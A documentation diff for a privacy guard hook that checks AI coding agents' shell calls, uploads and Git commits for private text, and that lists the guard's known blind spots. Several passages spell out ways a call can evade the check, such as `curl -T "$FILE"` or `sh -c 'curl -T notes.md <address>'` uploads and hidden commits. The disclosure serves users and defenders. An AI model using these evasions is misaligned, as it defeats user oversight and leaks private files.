@@ -27,31 +27,58 @@ came from.
 The guard knows private text by its words. A run of 24 words from a private
 file or a saved entry is private wherever it appears, and so is an exact copy
 of a private file. Anything a call sends is checked in full: the text of the
-call, a file it attaches or uploads, and what a commit would take.
+call, a file it names to attach or upload, and what a commit would take.
+
+It knows the words of the files a project registers, of every file under
+`privacy_roots`, and of the Markdown files that lie directly in the context
+root, in a folder of `workspaces` or in a project's `context_dir`, or in one
+of their `projects`, `customers`, `meetings`, `source-updates` and `local`
+folders. Any other file in the context root, such as `notes.txt` or
+`archive/plan.md`, is private by its path alone: a call may not send the file,
+and may repeat its words. Name its folder in `privacy_roots` to have its words
+known too.
 
 These stay allowed, because they keep private data on your computer:
 
 - The file read, write and edit tools on a private file, when the call
   carries only the path and the content or edit. The text is still checked
   for credentials.
-- `ls`, `cat`, `head -n`, `tail -n` and `grep` when every file named is
-  private.
-- `glow-up` commands that take private files.
-- A patch that touches only private files.
-- A bare `rm -- <files>`, or a deletion-only patch, for a run's own input
-  files.
+- Commands that only read and print: `cat`, `cut`, `grep`, `egrep`, `fgrep`,
+  `head`, `ls`, `rg`, `sort`, `tail`, `uniq`, `wc`, and `sed -n` with line
+  numbers such as `1,20p`. One call can chain or pipe them, use `cd`, `echo`,
+  `printf`, `pwd`, `tr` and `true` between them, and name files with a
+  pattern such as `*.md`.
+- `glow-up` commands that take private files, `mkdir` of a private folder,
+  and `rm -- <files>` for a run's own input files, alone or in a call with
+  the commands above.
+- A patch that touches only private files, and a deletion-only patch for a
+  run's own input files.
 
-These are refused when they name a private file:
+A call that names a private file is refused when it also holds one of these:
 
-- A pipe, redirect, variable or command substitution.
-- A parenthesis outside quotes, because zsh runs `=(command)`.
-- A glob or a recursive delete.
+- Any other program, such as `find`, `awk`, `cp`, `curl` or a script, even one
+  that is not given the file.
+- An option the guard does not know to only read, such as `sort -o`,
+  `grep -R` or `tail -f`, or an option written after a file's name.
+- A redirect to a file other than `/dev/null`, a command substitution, a
+  parenthesis outside quotes, or a variable in a command that reads.
+- A private file and a file of another kind in one command. Two commands may
+  read them in one call: `cat <private file>; cat <other file>`.
 - A patch that mixes private and public files.
-- Deleting canonical context.
-- A symlinked attachment.
+- A deletion of canonical context.
 
-So run a command that names a private file by itself, with nothing chained to
-it.
+A symlink counts as the file or folder it leads to. One that leads to a
+private file is private wherever it lies, and any other is read as the file
+itself would be.
+
+No file whose words the guard knows may be a symlink, nor may a folder on the
+way to it, and every file and folder the settings register has to be there.
+Until that is so the guard refuses every call, with a reason that starts with
+`linked-` or with `hook-validation`. In a terminal, `find <folder> -type l`
+lists the symlinks of your context folder or of a privacy root, and
+`glow-up status` names the setting or the file to fix. A private file that
+cannot be opened stops every call too, and `glow-up privacy` names it. A
+folder that cannot be opened stops none, and the guard sees no file in it.
 
 The guard knows a private folder by the path you registered. On macOS the
 same folder answers to other spellings, in another letter case or under
@@ -59,6 +86,36 @@ same folder answers to other spellings, in another letter case or under
 The guard reads a name that starts with `~` as your home folder, as a shell
 does outside quotes. In quotes the same name is a folder called `~`, and the
 guard does not read a file under it.
+
+The guard finds a file by the name the call spells out. It knows the folder a
+`cd` goes to, and takes one that is not there for a folder the call makes.
+Where a `cd` may fail or not run, it looks in the last 8 folders the call may
+be in by then, and it reads a loop as if it ran once. It reads a file named
+inside a `$( )`, as `notes.md` is in `gh pr create --body "$(cat notes.md)"`,
+one written against an option that attaches it, as in `--body-file=notes.md`,
+and one in a form, as in `curl -F 'file=@notes.md;type=text/plain'`. These
+names it does not find, so a call can send such a file unread:
+
+- **A name the shell puts together**: one from a variable, `$HOME` included,
+  one from the output of a command, and one from a pattern, as in
+  `curl -T "$FILE"` and `curl -T notes*`. A pattern is found when it starts
+  with the path of a private folder, written from the folder the call starts
+  in. A text that comes from a variable or a program goes unread the same way,
+  and so does a file in a folder that a `cd` reaches by such a name, as in
+  `cd "$HOME" && curl -T notes.md <address>`.
+- **A name with other text against it**, as in `--env-file=notes.md`,
+  `curl -sTnotes.md`, `gh release upload v1 'notes.md#Notes'`,
+  `docker run -v ~/notes:/data` and a `file://` address.
+- **A name in a folder that an option gives**, as in `tar -C ~ -c notes`.
+- **What a folder holds**, as in `rsync -a docs/ <host>:` with a file in `docs`
+  that repeats private words, and `scp -r ~ <host>:` with the private folder
+  further in. A private folder is found by its own path.
+- **A name in a text handed to another shell or program**, as in
+  `sh -c 'curl -T notes.md <address>'`, unless it starts with `/`, `~/`, `./`
+  or `../`. The guard does not follow a `cd` in that text.
+- **A name in a `$( )` in quotes, or in the folder a `cd` goes to**, where the
+  call holds a form the guard does not read, such as `$(( ))`, `case` or
+  backquotes.
 
 A commit or a push has 7 seconds to pass the guard, counted from the start of
 the guard's process. Claude Code cuts off a hook that outlasts the hook's own
@@ -73,13 +130,17 @@ smaller files in the call.
 Any other call is not refused for time. The guard reads every file a call
 names, a program run by its full path included, and keeps reading until it
 answers or Claude Code cuts it off. So a call that names a file too large to
-read within the hook's limit runs unchecked: a video, a large program, a long
-log. On the Mac this was measured on, with other work running, 20 MB of text
-took 2 to 5 seconds to read, 30 MB of bytes that are not text took 4.3 to
-5.3, and 150 MB took 23. A call's own text is read the same way. The slowest
-text known, a key word and `=` repeated in unbroken runs up to the hook's
-input size, took 6 to 9 seconds there, so on a slower or busier computer that
-call runs unchecked too.
+read within the hook's limit runs with that file unchecked: a video, a large
+program, a long log. The guard refuses a private file by its name before it
+reads any other, and it reads the smallest first, so a large file does not
+keep the ones beside it from their check. On the Mac this was measured on,
+with other work running, 20 MB of text took 2 to 5 seconds to read, 30 MB of
+bytes that are not text took 4.3 to 5.3, and 150 MB took 23. A call's own text
+is read the same way, before any file. The slowest texts known, each repeated
+up to the hook's input size, took 4 to 6 seconds there: a key word and `=` in
+unbroken runs, and one-letter programs joined by `|`. With three kinds of
+encoded characters in it, such as `%41` and `&amp;`, the first took 29,
+because the guard reads each way to decode them, and that call runs unchecked.
 
 Bytes in a program can read as a key assignment. On that Mac two of the five
 Homebrew programs over 20 MB are refused with `credential-assignment` when a
@@ -112,9 +173,7 @@ folder is refused, whether it reads, writes, lists, sends or copies there, as
 a rule with `private-path-egress`. A settings folder inside your context root
 or a privacy root is the exception: there a call may open, list or write a
 file of the index's folder as it may any private file, and still may not send
-or copy one. A word of a call that holds the folder's name costs the guard a
-look at the disk: a call of 250,000 characters made of such words alone took
-2.6 seconds where release 0.3.4 took 1.5.
+or copy one.
 
 A hook gives its answer before it keeps the index. The client waits for a hook
 to end and drops the answer of one it cuts off, so keeping the index has
@@ -160,18 +219,19 @@ a rule with `unreadable-file`. Run the call again.
 
 The refusal of a path in the index's folder goes by the paths a call spells
 out, and the guard sees only the calls a client shows it. A call that reaches
-the folder another way is not refused by it. Such ways include a `cd` first, a
-shell pattern, a variable, braces or a command substitution, a path a program
-puts together, a command that walks the settings folder as `tar` or `grep -r`
-does, a `file://` address, and another name of the same volume. A program an
-agent runs, or anything else that can write to the settings folder, can put
-another index in the kept one's place, as it can change the settings file that
-says what the guard checks. A copy made to match your current files is used as
-it is, so private words it leaves out pass the guard until a private file or a
-saved entry next changes. Delete the folder yourself to have the index built
-again. The index holds none of your words, so the guard knows it by its folder
-alone: a copy made elsewhere, or the folder spelled in another letter case on
-a volume that ignores case, is a file like any other to the guard.
+the folder another way is not refused by it. Such ways include a shell
+pattern, a variable, braces or a command substitution, in a path or in a `cd`
+before it, a path a program puts together, a command that walks the settings
+folder as `tar` or `grep -r` does, a `file://` address, and another name of
+the same volume. A program an agent runs, or anything else that can write to
+the settings folder, can put another index in the kept one's place, as it can
+change the settings file that says what the guard checks. A copy made to match
+your current files is used as it is, so private words it leaves out pass the
+guard until a private file or a saved entry next changes. Delete the folder
+yourself to have the index built again. The index holds none of your words, so
+the guard knows it by its folder alone: a copy made elsewhere, or the folder
+spelled in another letter case on a volume that ignores case, is a file like
+any other to the guard.
 
 The folder is the guard's own. It writes over a file named
 `disclosure-index.json` there. On a volume that ignores letter case it writes
@@ -223,22 +283,23 @@ answer.
 
 A file outside your private context can hold a run of private words. A note
 you keep in a repository and also saved as a memory entry is one example. A
-call that only opens such a file on your computer is checked for credentials
-and symlinks, and the words already in the file are left alone:
+call that only opens such a file on your computer is checked for credentials,
+and the words already in the file are left alone:
 
 - The file read, write and edit tools, when the call carries only the path,
   a line range, and the content or edit.
 - A patch that only adds or updates files.
-- `cat`, `head -n`, `tail -n`, `grep`, `ls` and `rm`, each run alone on files
-  you name.
-- `git add` and `git diff`, each run alone on files you name, with or without
-  `git -C <directory>`. `git diff` may take `--cached` or `--staged`.
+- The commands above that only read, alone, chained or piped with each other.
+  `ls` prints names, so the guard reads no file it lists.
+- `rm`, `git add` and `git diff`, each run alone on files you name. The Git
+  commands may take `git -C <directory>`, and `git diff` may take `--cached`
+  or `--staged`.
 
 The text a call writes is still checked, so a write, an edit or a patch is
 refused when its own text holds the private words. Every other call that
-names the file gets the full check and is refused: a pipe, a redirect or a
-chained command, an upload, a script or a formatter run on the file, and a
-commit that stages the private words as new text.
+names the file gets the full check and is refused: a redirect to a file, an
+upload, a script or a formatter run on the file, a command chained to the
+`rm` or the `git add`, and a commit that stages the private words as new text.
 
 Git can pass a file to a program your repository's Git settings name, such
 as a clean filter or a diff driver. The guard does not read those settings,
@@ -254,18 +315,19 @@ its call could put in it:
   cherry-pick, revert or `git am` commits what is staged, and gets this check.
   So does `git am --resolved`.
 - The message file named with `-F` or `--file`, read from the folder Git runs
-  in, which `-C` can set.
+  in, which `-C` or a `cd` before it can set.
 - Tracked files as they are on disk, when the commit stages on its own with
-  `-a`, `--all` or named paths, or holds a word the guard does not know, such
-  as a redirect to a file.
+  `-a`, `--all` or named paths, or holds a file pattern or an option the guard
+  does not know.
 - New files as well, when another command runs before the commit in the same
   call, as in `git add -A && git commit`.
 
 Text the last commit already holds is not new, so it stays allowed. Both are
 read as Git stores them, so a file swapped with `git replace` is read as
-itself. A submodule or a nested repository adds only the commit it is on, so
-its files are not read. A plain file that stands where Git recorded a
-submodule is read like any tracked file. A redirect such as `2>&1` or
+itself. A symlink adds the path it leads to, which is read as its text. A
+submodule or a nested repository adds only the commit it is on, so its files
+are not read. A plain file that stands where Git recorded a submodule is read
+like any tracked file. A redirect such as `2>&1` or
 `&>/dev/null` does not end the command, so options after it still count as
 the commit's. A refusal from the files on disk starts with `unstaged-` and
 names the form that takes only what is staged:
@@ -273,85 +335,110 @@ names the form that takes only what is staged:
 then run the commit by itself.
 
 The files on disk are read whether the commit would take them or not. With
-another command before the commit in the same call, one new file over 8 MB,
-one new symlink, or more than 32 MB of new and changed files refuses the
-call. Run the commit by itself to leave them out.
+another command before the commit in the same call, one new file over 8 MB or
+more than 32 MB of new and changed files refuses the call. Run the commit by
+itself to leave them out.
+
+The guard reads a call the way a shell does. It follows commands that are
+chained, piped, grouped in parentheses, run in an `if` or a loop, or written
+over several lines, and it knows the folder a `cd` goes to. A message can be a
+text of several lines, given as `-m "$(cat <<'EOF' ... EOF)"` or as
+`-F - <<'EOF'`.
+
+A name or a text that only mentions a commit or push is no commit: a branch
+called `fix/git-push-hang`, `git log --grep commit`, `git grep 'git push'` or
+`echo 'then git push'`. A program in the same call, such as a script or a test
+run, could run such a text. When the call holds one, the guard refuses a text
+that mentions a commit or push if it is piped on, put in a file, or given to a
+command that writes files, such as `cp` or `tee`.
 
 The guard refuses a commit or push when it cannot tell what the call would
-take, and names the same form:
+take, and names the same form. These are the reasons:
 
-- A line that holds `git` and, after it, `commit` or `push`, where the guard
-  reads no commit or push. `git log --grep commit` is one. A `--continue` step
-  in the same call does not stand in for that commit or push.
-- A line that holds `git` and, after it, `--continue` or `--resolved`, where
-  the guard reads no commit, no push and no step that goes on after a stop.
-  Another program's option counts, so `git status && turbo run lint --continue`
-  is refused. Run the two as separate calls.
-- A call that holds a commit or push and a line that ends in a backslash.
-  Write each command on one line.
-- A call that holds a commit or push and the word `cd`, `pushd`, `popd` or
-  `chdir`, a `$`, a backquote, `GIT_`, `--git-dir` or `--work-tree`. The guard
-  reads the whole call, so a commit message or a folder's name that holds one
-  is refused too. Name the repository with `git -C` and put the message in a
-  file. A step that goes on after a stop is held to the same rule, so
-  `GIT_EDITOR=true git rebase --continue` is refused: run
-  `git -C <repository> rebase --continue` by itself. If Git then waits for an
-  editor, give the repository one that does nothing first, with
-  `git -C <repository> config core.editor true`.
-- A commit after a forced add, `git add -f`, in the same call. Git ignores
-  the file, so only the check of what is staged can read it.
-- A commit or push written right after an opening parenthesis or brace, as
-  in `(git commit -am <message>)`, or in a call that holds `=(`, `<(` or `>(`.
-- A commit or push in a repository whose `core.worktree` setting puts its
-  files outside it.
+- **A word only the shell knows.** A variable, backquotes or `$( )` in a
+  commit's message, options or file names, apart from the `cat` form above. The
+  same goes for the message of a tag or a note, for the words of a `git add`,
+  a merge or a rebase in the same call, and for what is piped or redirected
+  into `git commit -F -`. A pipe can hold what any command of the call prints,
+  so with one the whole call may hold no such word, no file pattern and no
+  braces. Put the message in a file. A push may hold such words, as in
+  `git push origin "$BRANCH"`.
+- **A message in the `cat` form that names a commit or push itself.** The
+  bash of macOS can end such a text early and run the rest. Put the message
+  in a file.
+- **An unknown folder.** A `cd` to a variable or to a folder that is not
+  there, a `cd` in a loop, before the commit or after it, a `cd` that can fail
+  and let the commit run all the same, `pushd` and `popd`. Write
+  `cd <folder> && git commit`, or name the repository with `git -C`.
+- **A new repository.** `git init && git add . && git commit` in one call. Run
+  `git init` and `git add` in a call before the commit.
+- **Another repository, setting or editor.** `GIT_DIR` and variables like it,
+  `HOME`, `CDPATH`, `--git-dir`, `--work-tree`, a `core.worktree` setting that
+  puts the files outside the repository, and `-c` with a setting other than a
+  name, an email, a color, `commit.gpgsign` or an editor that does nothing. An
+  editor can write the message, so `EDITOR`, `VISUAL` and `GIT_EDITOR` may
+  only be `true` or `:`, as in `GIT_EDITOR=true git rebase --continue`.
+- **A program that is given the commit.** `sh -c`, `xargs`, `eval`, `trap`,
+  `find -exec`, `env`, `sudo`, `timeout`, a function, an alias or
+  `git submodule foreach`, and any program whose own words hold `git` and
+  then `commit` or `push`, as in `python3 -c "print('git push')"`. Programs
+  that only print or search are the exception.
+- **Some Git commands that name a commit or a push**: `git lfs push`,
+  `git subtree push` and `git cat-file commit HEAD`, and one that names an
+  alias beside a commit or push, as in `git config --get alias.co; git push`.
+  Run the first three in a terminal of your own, and the last in a call by
+  itself.
+- **Git under another name**, such as `git.exe`, `git-commit` or a path other
+  than `/usr/bin/git` and `/opt/homebrew/bin/git`. Write `git`.
+- **A forced add before the commit**, `git add -f`, in the same call. Git
+  ignores the file, so only the check of what is staged can read it.
+- **A form the guard does not read**: `case`, `<( )`, `$(( ))`, `$'...'`, a
+  `}` after a program's words, a message file named by a pattern, and braces
+  that hold an option, as in `-m {<message>,-a}`. So is a heredoc whose tag has
+  no quotes, when it holds a `$`, a backquote, two backslashes in a row or a
+  line that ends in one. Quote the tag, as in `<<'EOF'`.
 
-The commit check runs for the shell tools the guard knows by name, among
-them Claude Code's Bash and Monitor and Codex's shell and exec tools. It
-reads every text of the call as a command, the description beside a command
-included. A command given as a list of words is read as the one line it runs
+The commit check runs for the shell tools the guard knows by name, among them
+Claude Code's Bash and Monitor and Codex's shell and exec tools. It reads
+every text of the call as a command, except the description Claude Code puts
+beside one. A command given as a list of words is read as the one line it runs
 as, and each word is read as a text of its own too, because a word can be a
 script handed to a shell. So a word that holds `git` and then `commit` or
-`push` is refused where the same command written as one line passes: a
-commit message that quotes a command, or a folder named
-`git-tools/push-service`. Put the message in a file. A command some other
-tool runs gets the rest of the guard without the commit check.
+`push` is refused where the same command written as one line passes: a commit
+message that quotes a command, or a folder named `git-tools/push-service`. Put
+the message in a file. A command some other tool runs gets the rest of the
+guard without the commit check.
 
 The guard reads the files and what is staged before the call runs. It is a
 check of ordinary commits, and a call can be written to get past it. These
 are the ways known so far:
 
 - What an earlier command in the same call changes: a file it creates or
-  checks out from another branch, a stash it applies, or text it stages from
-  another commit with `git restore --staged`, `git reset`, `git read-tree` or
-  `git cherry-pick -n`.
+  checks out from another branch, an ignore file it edits, a stash it applies,
+  a link it points to another repository, a nested repository whose `.git` it
+  removes, or text it stages from another commit with `git restore --staged`,
+  `git reset`, `git read-tree` or `git cherry-pick -n`.
 - A file Git ignores, staged in the same call by anything but a plain
-  `git add -f`: inside parentheses, through `sh -c`, or with
-  `git update-index --add`.
+  `git add -f`: through `sh -c`, or with `git update-index --add`.
 - A commit Git builds from other commits or from patches, as
   `git cherry-pick`, `git merge` and `git am` do, `git am -r` after a stop,
-  and a commit made inside a script, through a Git alias, or after a Git hook
-  stages more.
+  and a commit made inside a script, through an alias of Git or of your shell,
+  or after a Git hook stages more.
+- A message that a program prints, as in `python3 notes.py | git commit -F -`.
+- An author's name, an email or a setting that a variable or a command gives,
+  as in `GIT_AUTHOR_NAME="$X"` or `git config user.name "$X"`.
+- Another folder or repository that a sourced file or your shell's own setup
+  leads to: `source env.sh && git commit` where `env.sh` holds a `cd` or sets
+  `GIT_DIR`, or a `cd` to a bare name where `CDPATH` is set and not exported.
 - A file marked assume-unchanged, and a file taken out of the index that is
   still on disk. A commit of named paths takes both.
 - A file Git stores in another form than it has on disk, through
   `working-tree-encoding` or a clean filter, until it is staged.
-- A message file or a repository under a folder named `~`. In quotes or
-  after `--file=` a shell leaves the `~` as it is, and the guard reads it as
-  your home folder.
 - A command written to hide the commit: `git` in capitals, a pattern in place
   of the program's name, a line break inside quotes or `$( )` before `commit`,
-  an empty `${...}` or `$()` inside the word, or the word kept in a variable
-  that an earlier line sets.
-- A commit or push the guard cannot read beside one it does read: the word
-  `commit` built by brace expansion, zsh's `=git`, a redirect written between
-  `git` and `commit`, or a commit run through `sh -c`. A step that goes on
-  after a stop stands in for another step the same way.
-- A redirect written against a word, with no blank before it. The guard reads
-  `-C <folder>>out` and `-F <file>>/dev/null` as one word each, so it checks a
-  folder of that longer name, or reads no message file.
-- A commit's own words written to mislead: an option built by brace
-  expansion, as in `-m {<message>,-a}`, and a message file named right after
-  `--trailer -F`.
+  an empty `${...}` or `$()` inside the word, or the word kept for a later
+  command in a variable, in `$_` or in a message Git stores, such as a stash's.
+- A message file named right after `--trailer -F`.
 - In a command given as a list of words: a message file whose own name reads
   as a commit or push, such as a file called `git push`, and a list a tool
   nests under another key than `command` or `cmd`.
